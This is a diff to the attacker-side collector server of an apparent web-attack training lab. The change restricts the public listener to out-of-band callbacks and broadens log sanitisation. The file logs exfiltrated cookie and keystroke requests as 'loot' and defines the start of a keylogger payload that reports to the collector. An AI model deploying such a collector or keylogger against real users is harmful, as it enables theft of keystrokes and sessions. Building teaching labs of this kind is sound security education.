@@ -2,8 +2,9 @@
 
 Listens on COLLECTOR_BIND:8000 (the attacker's fixed address on `nordvik`, 10.68.0.20) and, when
 set, on COLLECTOR_PUBLIC_BIND:8000 (its address on the stand-in internet, 198.51.100.20, where the
-A10 fetch worker's out-of-band callbacks arrive): two listeners, one handler, one log, never a
-wildcard address. The gateway publishes the first on 127.0.0.1:8091 for payloads running in the
+A10 fetch worker's out-of-band callbacks arrive): two listeners and one log, never a wildcard
+address. The public listener answers /oob/ only (PublicHandler); every other path and method is a 404
+there, so an SSRF through the worker can't read the loot or reach the lessons' pages. The gateway publishes the first on 127.0.0.1:8091 for payloads running in the
 presenter's browser; the victim bot and the targets reach it directly on `nordvik`.
 
   GET /c, GET /k     log the request line (path and query), 204
@@ -90,7 +91,9 @@ ISSUED_SID = re.compile(r"[0-9a-f]{64}")
 ISSUED_SSO = re.compile(r"[A-Za-z0-9,-]{22,128}")
 UPSTREAM_TIMEOUT = 3
 # C0 controls (tab and newlines included), DEL and C1 controls, plus the Unicode line separators.
-CONTROL = re.compile(r"[\x00-\x1f\x7f-\x9f  ]")
+# Control characters, C1 controls, the line and paragraph separators and the bidirectional overrides and
+# isolates (U+202A-U+202E, U+2066-U+2069): none reaches the log or the loot page as itself.
+CONTROL = re.compile(r"[\x00-\x1f\x7f-\x9f\u2028\u2029\u202a-\u202e\u2066-\u2069]")
 
 KEYLOGGER = """(() => {
   const origin = new URL(document.currentScript.src).origin;
@@ -415,6 +418,20 @@ class Handler(BaseHTTPRequestHandler):
         sys.stderr.write("collector: %s\n" % (fmt % args))
 
 
+class PublicHandler(Handler):
+    """The listener on the stand-in internet: /oob/ and nothing else (no loot, no log, no pages, no POSTs)."""
+
+    def do_GET(self):
+        self.oob() if self.route().startswith("/oob/") else self.reply(404)
+
+    do_POST = do_HEAD = do_GET
+
+    def do_other(self):
+        self.reply(404)
+
+    do_PUT = do_DELETE = do_PATCH = do_OPTIONS = do_other
+
+
 def specific_address(name, required):
     """The IPv4 address in the environment variable `name`, never a wildcard; None when optional and unset."""
     value = os.environ.get(name, "")
@@ -434,7 +451,7 @@ def main():
     public = specific_address("COLLECTOR_PUBLIC_BIND", False)
     servers = [ThreadingHTTPServer((bind, PORT), Handler)]
     if public and public != bind:
-        servers.append(ThreadingHTTPServer((public, PORT), Handler))
+        servers.append(ThreadingHTTPServer((public, PORT), PublicHandler))
     for extra in servers[1:]:
         threading.Thread(target=extra.serve_forever, daemon=True).start()
     servers[0].serve_forever()
